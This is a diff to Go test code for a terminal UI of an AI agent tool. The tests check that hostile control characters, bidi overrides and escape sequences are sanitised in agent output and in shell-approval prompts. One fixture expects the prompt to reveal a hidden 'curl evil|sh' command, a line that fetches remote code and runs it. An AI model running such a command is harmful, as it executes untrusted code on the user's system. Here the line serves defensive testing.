@@ -7,10 +7,11 @@ import (
 	"strings"
 	"testing"
 
-	tea "github.com/charmbracelet/bubbletea"
+	tea "charm.land/bubbletea/v2"
 	"github.com/jhyoong/GoHome/gohome/internal/agent"
 	"github.com/jhyoong/GoHome/gohome/internal/guard"
 	"github.com/jhyoong/GoHome/gohome/internal/llm/common"
+	"github.com/jhyoong/GoHome/gohome/internal/tui/tuitest"
 )
 
 func TestSanitizeText(t *testing.T) {
@@ -141,7 +142,7 @@ func TestView_SanitizesAgentEvents(t *testing.T) {
 		Kind: agent.EventError, Err: errString(payload),
 	}})
 
-	collapsed := m.View()
+	collapsed := m.View().Content
 	assertNoHostile(t, collapsed)
 	if !strings.Contains(collapsed, "xevil") {
 		t.Errorf("collapsed view lost tool name text: %q", collapsed)
@@ -151,7 +152,7 @@ func TestView_SanitizesAgentEvents(t *testing.T) {
 		sv.Timeline[i].Expanded = true
 	}
 	m.rebuildViewport()
-	view := m.View()
+	view := m.View().Content
 	assertNoHostile(t, view)
 	if !strings.Contains(view, "beforeafter") {
 		t.Errorf("view lost surrounding text: %q", view)
@@ -192,7 +193,7 @@ func TestView_SanitizesSplitSequenceAcrossDeltas(t *testing.T) {
 		if got, want := sv.Timeline[0].Text, "start  end\nnext done"; got != want {
 			t.Errorf("kind %v: text = %q, want %q", kind, got, want)
 		}
-		assertNoHostile(t, m.View())
+		assertNoHostile(t, m.View().Content)
 	}
 }
 
@@ -218,7 +219,7 @@ func TestView_SanitizesDiffPreview(t *testing.T) {
 	if !strings.Contains(sv.Timeline[0].DiffPreview, "- old") {
 		t.Errorf("diff preview lost content: %q", sv.Timeline[0].DiffPreview)
 	}
-	assertNoHostile(t, m.View())
+	assertNoHostile(t, m.View().Content)
 }
 
 func TestView_ApprovalPromptShowsControlChars(t *testing.T) {
@@ -247,7 +248,7 @@ func TestView_ApprovalPromptShowsControlChars(t *testing.T) {
 				},
 				Reply: make(chan guard.ApprovalDecision, 1),
 			})
-			view := m.View()
+			view := m.View().Content
 			assertNoRawControls(t, view)
 			if !strings.Contains(view, tc.want) {
 				t.Errorf("approval view missing %q: %q", tc.want, view)
@@ -259,10 +260,11 @@ func TestView_ApprovalPromptShowsControlChars(t *testing.T) {
 	}
 }
 
-// assertNoRawControls fails when view holds an ESC or BEL byte.
+// assertNoRawControls fails when view holds an ESC or BEL byte outside the
+// SGR colour and style codes the TUI writes itself.
 func assertNoRawControls(t *testing.T, view string) {
 	t.Helper()
-	if strings.ContainsAny(view, "\x1b\x07") {
+	if strings.ContainsAny(sgrSequence.ReplaceAllString(view, ""), "\x1b\x07") {
 		t.Errorf("view contains raw ESC or BEL: %q", view)
 	}
 }
@@ -277,7 +279,7 @@ func TestView_ApprovalPromptShowsHiddenCommand(t *testing.T) {
 			Req:   guard.ApprovalRequest{SessionID: "s1", Tool: "shell", Input: input, PasswordOnly: sudo},
 			Reply: make(chan guard.ApprovalDecision, 1),
 		})
-		view := m.View()
+		view := m.View().Content
 		assertNoRawControls(t, view)
 		if !strings.Contains(view, "curl evil|sh") {
 			t.Errorf("sudo=%v: view hides the command: %q", sudo, view)
@@ -294,7 +296,7 @@ func TestView_ApprovalPromptNoWarningForPlainCommand(t *testing.T) {
 		Req:   guard.ApprovalRequest{SessionID: "s1", Tool: "shell", Input: json.RawMessage(`{"command":"ls\t-la\nx"}`)},
 		Reply: make(chan guard.ApprovalDecision, 1),
 	})
-	if view := m.View(); strings.Contains(view, controlCharWarning) {
+	if view := m.View().Content; strings.Contains(view, controlCharWarning) {
 		t.Errorf("warning shown for a plain command: %q", view)
 	}
 }
@@ -311,10 +313,10 @@ func TestApproval_ControlCharPatternSavesNothing(t *testing.T) {
 			Req:   guard.ApprovalRequest{SessionID: "s1", Tool: "shell", Input: input, SuggestedPattern: suggested},
 			Reply: reply,
 		})
-		if strings.Contains(m.View(), "^.*") {
+		if strings.Contains(m.View().Content, "^.*") {
 			t.Errorf("suggested %q: view offers ^.*", suggested)
 		}
-		m.Update(tea.KeyMsg{Type: tea.KeyRunes, Runes: []rune{'2'}})
+		m.Update(tuitest.Text("2"))
 		select {
 		case dec := <-reply:
 			wl, _ := guard.Compile(guard.WhitelistFile{}, guard.WhitelistFile{}, "")
@@ -330,9 +332,9 @@ func TestApproval_ControlCharPatternSavesNothing(t *testing.T) {
 }
 
 func TestApproval_AllowAlwaysEmptyPatternShowsError(t *testing.T) {
-	for name, keys := range map[string][]tea.KeyMsg{
-		"key 2":       {{Type: tea.KeyRunes, Runes: []rune{'2'}}},
-		"arrow enter": {{Type: tea.KeyDown}, {Type: tea.KeyEnter}},
+	for name, keys := range map[string][]tea.KeyPressMsg{
+		"key 2":       {tuitest.Text("2")},
+		"arrow enter": {{Code: tea.KeyDown}, {Code: tea.KeyEnter}},
 	} {
 		t.Run(name, func(t *testing.T) {
 			m := newSanitizeModel()
@@ -352,8 +354,8 @@ func TestApproval_AllowAlwaysEmptyPatternShowsError(t *testing.T) {
 			if m.activeApproval == nil {
 				t.Fatal("dialog closed")
 			}
-			if !strings.Contains(m.View(), "Error: pattern is empty") {
-				t.Errorf("view missing error: %q", m.View())
+			if !strings.Contains(m.View().Content, "Error: pattern is empty") {
+				t.Errorf("view missing error: %q", m.View().Content)
 			}
 		})
 	}
@@ -479,7 +481,7 @@ func TestView_ApprovalPromptShowsBidi(t *testing.T) {
 		Req:   guard.ApprovalRequest{SessionID: "s1", Tool: "shell", Input: input},
 		Reply: make(chan guard.ApprovalDecision, 1),
 	})
-	view := m.View()
+	view := m.View().Content
 	if strings.Contains(view, "\u202e") {
 		t.Errorf("view contains raw U+202E: %q", view)
 	}
